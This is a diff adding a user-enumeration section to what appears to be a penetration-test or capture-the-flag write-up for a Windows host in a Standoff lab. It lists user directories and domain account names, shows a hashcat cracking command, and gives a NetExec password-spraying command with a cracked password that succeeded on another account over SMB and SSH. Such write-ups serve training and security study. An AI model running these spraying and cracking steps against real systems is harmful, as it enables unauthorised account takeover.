@@ -253,6 +253,51 @@ hashcat -m 5600 -a3 ./hash.txt ./rockyou.txt
 
 ## User enumeration
 
+- From the reverse shell, the directory `C:\Users` was listed, and a number of user home directories
+were found on the target.
+
+```
+ Directory of C:\Users
+
+24.03.2025  18:27    <DIR>          .
+31.07.2024  13:44    <DIR>          Administrator
+20.06.2026  15:30    <DIR>          emma.shutova
+02.08.2024  09:00    <DIR>          exited3n
+30.06.2026  21:22    <DIR>          httpd
+31.07.2024  16:57    <DIR>          marat.kiselev
+24.03.2025  18:27    <DIR>          ptdadmin
+```
+
+- Further more, with the `net user` command, we get a better idea of all account names configured on the machine (including AD accounts).
+
+```
+<SNIP>
+Administrator            ajgul.zharkova           ajrat.nikolaev
+ajrat.tereshko           ajrat.ushakov            albert.dolgikh                 
+albert.losev             aleksand.panteleev       alesya.yashina                 
+alevtina.erofeeva        alevtina.kozina          alfiya.zyryanova               
+angelina.tarakanova      anton.kirilenko          anton.ovchinnikov        
+arkadij.belskij          arkadij.galkin           artem.kondratev 
+<SNIP>
+```
+
+- A user list file was out of all these usernames called `users.txt`, and the earlier cracked password was sprayed against all these usernames to find instances of password reuse.
+
+```
+nxc smb carbon.standalone.stf -u users.txt -p 'RMysterio1' --continue-on-success | grep -v 'STATUS_LOGON_FAILURE'
+```
+
+- In addition to the originally compromised `standoff\httpd` account, the password also worked for the account `marat.kiselev`.
+
+![password reuse on marat.kiselev](./07.png)
+
+![password reuse on marat.kiselev](./08.png)
+
+- The same password also worked for the account `marat.kiselev` over SSH, granting a full interactive shell as the user.
+
+![password reuse on marat.kiselev over SSH](./09.png)
+
+
 ## SSH Access
 
 ## Recon in AD domain
